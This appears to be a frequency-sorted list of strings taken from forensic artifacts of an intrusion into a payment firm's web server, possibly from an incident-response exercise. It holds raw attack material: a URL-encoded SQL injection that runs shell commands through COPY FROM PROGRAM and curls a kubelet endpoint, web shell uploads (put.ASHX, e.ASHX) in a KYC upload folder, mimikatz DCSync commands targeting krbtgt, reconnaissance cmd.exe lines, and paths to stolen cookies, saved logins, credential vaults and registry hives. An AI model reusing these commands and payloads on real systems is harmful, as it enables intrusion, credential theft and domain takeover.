+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.OOBE_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__MetaData__B76BE66D46C355931939D8CF818D03FD_68DC46933CF3DE41CC968E0
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.OOBE_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__Content__B76BE66D46C355931939D8CF818D03FD_68DC46933CF3DE41CC968E07
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__declarative_performance_observer.db
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__DashTrackerDatabase-journal
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Crashpad__metadata
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__CertificateRevocation__6498.2026.10.20__manifest.json
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__CertificateRevocation__6498.2026.10.20__crl-set
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__TokenBroker__Cache__e8ddd4cbd9c0504aace6ef7a13fa20d04fd52408.tbres
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__MetaData__B76BE66D46C355931939D8CF818D03FD_68DC46933CF3DE41CC968E07
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__MetaData__26C212D9399727259664BDFCA073966E_912C3CA51DE6018A7BE4CA7B
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__Content__77EC63BDA74BD0D0E0426DC8F8008506
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Microsoft.WidgetsPlatformRuntime_8wekyb3d8bbwe__Settings__roaming.lock
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Clipchamp.Clipchamp_yxz26nhyzhsrt__Settings__roaming.lock
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__A
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__Edge__User_Data__Default__Secure_Preferences
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__Edge__User_Data__Default__Network__Cookies
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__Edge__User_Data__Default__DIPS-wal
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultIntro.svg
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__OneDriveLocal__26.213.1101.0009__images__darkTheme__vaultIntro.svg
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__CxP.db-wal
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Roaming__Microsoft__Protect__S-1-5-21-2125119760-3374649821-188723107-1114__BK-MIZAN
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__OneDrive__settings__Personal__ECSConfig.json
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Network__Cookies
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__HubApps_Icons
+     10 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__HubApps
+     10 =C:=C:\inetpub\mizanpay\uploads\kyc\CUS-777777
+     10 /api/track?ref=TX%27%3B%20CREATE%20TABLE%20IF%20NOT%20EXISTS%20artex_out_252%28out%20text%29%3B%20DELETE%20FROM%20artex_out_252%3B%20COPY%20artex_out_252%20FROM%20PROGRAM%20%27sh%20-c%20%22curl%20-sk%20-m%2010%20https%3A%2F%2F10.10.3.11%3A10250%2Fpods%20-o%20%2Ftmp%2Fpn.json%3B%20python3%20-c%20%22import%20re%2Cio%3Bs%3Dopen%28%27%27%2Ftmp%2Fpn.json%27%27%29.read%28%29%3Bi%3Ds.find%28%27%27pentest
+      9 TX%27%3B%20CREATE%20TABLE%20IF%20NOT%20EXISTS%20artex_out_252%28out%20text%29%3B%20DELETE%20FROM%20artex_out_252%3B%20COPY%20artex_out_252%20FROM%20PROGRAM%20%27sh%20-c%20%22curl%20-sk%20-m%2010%20https%3A%2F%2F10.10.3.11%3A10250%2Fpods%20-o%20%2Ftmp%2Fpn.json%3B%20python3%20-c%20%22import%20re%2Cio%3Bs%3Dopen%28%27%27%2Ftmp%2Fpn.json%27%27%29.read%28%29%3B
+      9 schtasks 
+      9 s\adm.r.cruz\AppData
+      9 s\adm.r.cruz\
+      9 ?ref=TX%27%3B%20CREATE%20TABLE%20IF%20NOT%20EXISTS%20artex_out_252%28out%20text%29%3B%20DELETE%20FROM%20artex_out_252%3B%20COPY%20artex_out_252%20FROM%20PROGRAM%20%27sh%20-c%20%22curl%20-sk%20-m%2010%20https%3A%2F%2F10.10.3.11%3A10250%2Fpods%20-o%20%2Ftmp%2Fpn.json%3B%20python3%20-c%20%22import%20re%2Cio%3Bs%3Dopen%28%27%27%2Ftmp%2Fpn.json%27%27%29.read%28%29%3Bi%3Ds.find%28%27%27pentest-hijack-ch
+      9 {&quot;error&quot;:&quot;program \&quot;sh -c \&quot;curl -sk -m 10 https://10.10.3.11:10250/pods -o /tmp/pn.json; python3 -c \&quot;import re,io;s=open(&#39;/tmp/pn.json&#39;).read();i=s.find(&#39;pentest-hijack-check&#39;);print(re.sub(r&#39;\\s+&#39;,&#39; &#39;,s[i-200:i+1400]) if i&gt;0 else &#39;absent&#39;)\&quot; 2&gt;&amp;1 | tr -d &#39;\\r&#39; | tr &#39;\\t&#39; &#39; &#39;\&quot;\&quot
+      9 /put.ASHX p=C:%5
+      9 POST</uploads/kyc/CUS-777777/e.ASHX
+      9 mk.exe  "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:<REDACTED-SMB-PASSWORD>"  
+      9 MiniDumpWriteDump failed
+      9 mimikatz is bound!
+      9 GetProcAddress(MiniDumpWriteDump) failed
+      9 \f.ASHX
+      9 /f.ASHX
+      9 \e.ASHX
+      9 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Roaming\Microsoft\Protect\S-1-5-21-2125119760-3374649821-188723107-1127\Preferred
+      9 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Microsoft\CryptnetUrlCache\MetaData\FB0D848F74F70BB2EAA93746D24D9749
+      9 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\V01.log
+      9 C:\Users\adm.r.cruz\Videos
+      9 C:\Users\adm.r.cruz\Pictures
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\desktop.ini
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\desktop.ini
+      9 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/desktop.ini
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Network Shortcuts
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft
+      9 \??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache\container.dat
+      9 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\WebCacheV01.dat
+      9 CUS-777777\put.ASHX
+      9 CUS-777777/put.ASHX
+      9 "cmd.exe" /c whoami /groups & echo ==ADM & net localgroup Administrators & echo ==TOOLS & dir C:\Temp & dir C:\Tools 2>&1 & where mimikatz.exe 2>&1 & dir C:\ProgramData | findstr /i "mimi rubeus"
+      9 "cmd.exe" /c cmd /c dir /b /a-d C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02* 2>&1
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\put.ASHX639321831389852560564
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i240_ws02__hives__SECURITY.hiv
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__OneDrive__settings__Personal__SyncEngineDatabase.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__OneDrive__settings__Personal__OCSI.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__Web_Data
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__LOG
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__CURRENT
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__NTUSER.hiv
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__SyncEngineDatabase.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__SurveyManagerState.json
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db-wal
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__global.ini
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__ECSConfig.json
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__CxP.db-wal
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__CxP.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__MANIFEST-000001
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__LOCK
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__AppData__Local__Microsoft__Vault__4BF4C442-9B8A-41A0-B380-DD4A704DDB28__EAF37DD1613D6D42430ADCF4345504EF6A30EF4F.vcrd
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__AppData__Local__Microsoft__Vault__4BF4C442-9B8A-41A0-B380-DD4A704DDB28__CA092D8C3FC1448CDB897BB6701A265B6EB09791.vcrd
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__AppData__Local__Microsoft__OneDrive__settings__PreSignInSettingsConfig.json
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__AppData__Local__Microsoft__OneDrive__settings__Personal__UXDatabase.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__LOG.old
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__SettingsDatabase.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__OneDrive__settings__Personal__SafeDelete.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__OneDrive__settings__CxP.db-shm
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__LOCK
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Sync_Data__LevelDB__000003.log
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__LOG
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws04__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__000003.log
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Roaming__Microsoft__Credentials__AF713DBCA58EDB2107CE74279F4C04C2
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Microsoft.WindowsNotepad_8wekyb3d8bbwe__LocalState__TabState__e3292304-df61-469a-8cef-591a4862ce71.bin
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__LocalState__ContentManagementSDK__Creatives__onesettings_waas_featuremanagement__imprbe
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__LocalState__ContentManagementSDK__Creatives__88000161__1796455882
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.WebExperience_cw5n1h2txyewy__LocalState__DiagOutputDir__StoreAppInstallerTest_Microsoft.StartExperiencesApp_8wekyb3d8bb
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.Core_cw5n1h2txyewy__Settings__roaming.lock
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CoreAI_cw5n1h2txyewy__Settings__settings.dat
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__VariationsSeedV2
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__VariationsSafeSeedV2
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__VariationsRuntimeSeedV2
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Local_State
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Last_Version
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__DashTrackerDatabase
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__Code_Cache__js__96443dfbf4d59514_0
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__Cache__Cache_Data__f_000014
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Crashpad__settings.dat
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__component_crx_cache__cde4f808f038aaffece9680c0356ded00c81c4559e0a431acb45d127
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__component_crx_cache__00af3f07b5abb71f6d30337e1eef62fa280f06ef19485c0cf6b72171
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__BrowserMetrics-spare.pma
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__ConstraintIndex__Input_{a674a884-1ad3-4b8e-8d14-334e63df0a66}__appsconversions.txt
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__Content__FB0D848F74F70BB2EAA93746D24D9749
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__Content__B76BE66D46C355931939D8CF818D03FD_68DC46933CF3DE41CC968E078
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__Content__26C212D9399727259664BDFCA073966E_912C3CA51DE6018A7BE4CA7BC
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy__AC__Microsoft__CryptnetUrlCache__Content__77EC63BDA74BD0D0E0426DC8F8008506
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Packages__Clipchamp.Clipchamp_yxz26nhyzhsrt__Settings__settings.dat
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Microsoft__Vault__4BF4C442-9B8A-41A0-B380-DD4A704DDB28__Policy.vpol
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws01__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__MANIFEST-000001
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__C__Users_d.okafor_AppData_Local_Microsoft_OneDrive_settings__Personal__SettingsDatabase.db-wal
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__Edge__User_Data__Default__History
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__Edge__User_Data__Default__declarative_performance_observer.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03__AppData__Local__Microsoft__Edge__User_Data__Default__BookmarkMergedSurfaceOrdering
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__OneDriveLocal__26.213.1101.0009__images__lightTheme__vaultFull.svg
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__C__Users_a.berg_AppData_Local_Microsoft_OneDrive_settings__Personal__UXDatabase.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Local_State
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Shortcuts
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__settings_diagnostic.log.old
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__settings_diagnostic.log
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__ServerCertificate
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__README
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__PreferredApps
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Preferences.bak
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Network_Action_Predictor
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__heavy_ad_intervention_opt_out.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__favorites_diagnostic.log
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Edge_Profile.ico
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__DIPS-wal
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__DIPS
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__declarative_performance_observer.db
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Affiliation_Database
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws02__AppData__Local__Microsoft__Credentials__DFBE70A7E5CC19A398EBF1B96859CE5D
+      9 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\CSC5C612EAAB6F54BD9BB2CBEC676E57743.TMP
+      9 certutil.exe.mui
+      9 : 37.27.52.19:5
+      8 velociraptor-client.agenticir.si
+      8 upn adm.r.cruz
+      8 \Treasury
+      8 svc_settleMIZAN
+      8 /s.ASHX
+      8 <RunAs User: MIZAN\adm.r.cruz
+      8 \put.ASHX
+      8 pay\uploads\kyc\CUS-777777\put.ASHX
+      8 ParameterBinding(Where-Object): name="InputObject"; value="put.ASHX"
+      8 ParameterBinding(Where-Object): name="InputObject"; value="mk.exe"
+      8 ParameterBinding(Where-Object): name="InputObject"; value="e.ASHX"
+      8 ParameterBinding(Resolve-DnsName): name="Name"; value="artex.agenticir.si"
+      8 ParameterBinding(GetStreamHash): name="RelatedPath"; value="C:\Temp\treasury\Settlements\SETTLE-20261206-1715.sig"
+      8 p00-fb8ba1a5be5349f59911cfedb8bb4414-f62ecb174be6d860-00
+      8 \\fs01\Treasury\Settlements
+      8 F:\NTDS\ntds.dit
+      8 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/desktop.ini
+      8 ExecQueryAsync: select __RELPATH, __RELPATH from Win32_Process
+      8 \Device\HarddiskVolume3\Windows\System32\comsvcs.dll
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\Microsoft\CryptnetUrlCache\MetaData\77EC63BDA74BD0D0E0426DC8F8008506
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\UsrClass.dat
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft_Corporation\ServerManager.exe_StrongName_m3xk0k0ucj0oj3ai2hibnhnv4xobnimj\10.0.0.0\user.config
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\ConnectedDevicesPlatform\L.adm.r.cruz\ActivitiesCache.db-shm
+      8 \Device\HarddiskVolume3\inetpub\mizanpay\uploads\kyc\CUS-777777\sp.exe
+      8 \Device\HarddiskVolume3\inetpub\mizanpay\uploads\kyc\CUS-777777\ps.exe
+      8 \Device\HarddiskVolume3\inetpub\mizanpay\uploads\kyc\CUS-777777\gp.exe
+      8 \Device\HarddiskVolume3\inetpub\mizanpay\uploads\kyc\CUS-777777\ep.exe
+      8 /C:/Users/adm.r.cruz/Pictures/desktop.ini
+      8 /C:/Users/adm.r.cruz/Downloads/desktop.ini
+      8 /C:/Users/adm.r.cruz/Desktop/desktop.ini
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Crypto\Keys\de7cf8a7901d2ad13e5c67c29e5d1662_92f3a1c8-8d3b-40e4-92e7-18a843909b0c
+      8 Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'.
+      8 "cmd.exe" /c cmd /c dir /b /a-d C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i230_ws03* 2>&1
+      8 "cmd.exe" /c cd C:\Temp & echo W05ld1JlcXVlc3RdClN1YmplY3QgPSAiQ049YWRtLnIuY3J1eiIKS2V5U3BlYyA9IDEKS2V5TGVuZ3RoID0gMjA0OApFeHBvcnRhYmxlID0gVFJVRQpNYWNoaW5lS2V5U2V0ID0gRkFMU0UKU01JTUUgPSBGQUxTRQpQcml2YXRlS2V5QXJjaGl2ZSA9IEZBTFNFClVzZXJQcm90ZWN0ZWQgPSBGQUxTRQpVc2VFeGlzdGluZ0tleVNldCA9IEZBTFNFClByb3ZpZGVyTmFtZSA9ICJNaWNyb3NvZnQgUlNBIFNDaGFubmVsIENyeXB0b2dyYXBoaWMgUHJvdmlkZXIiClByb3ZpZGVyVHlwZSA9IDEyC
+      8 "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & mk.exe "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:<REDACTED-SMB-PASSWORD>" > dc2.txt 2>&1 & ping -n 8 127.0.0.1 >nul & type dc2.txt
+      8 "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & mk.exe "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:<REDACTED-SMB-PASSWORD>" 2>&1
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__NTUSER.hiv
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__OneDrive__settings__Personal__global.ini
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Local_State
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__Network__Cookies
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__Login_Data
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__Local_Storage__leveldb__MANIFEST-000001
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws07__AppData__Local__Microsoft__Edge__User_Data__Default__History
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__OneDrive__settings__Personal__OCSI.db-shm
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws06__AppData__Local__Microsoft__Edge__User_Data__Default__Preferences
+      8 C:\inetpub\mizanpay\uploads\kyc\CUS-777777\i237_ws05__NTUSER.hiv
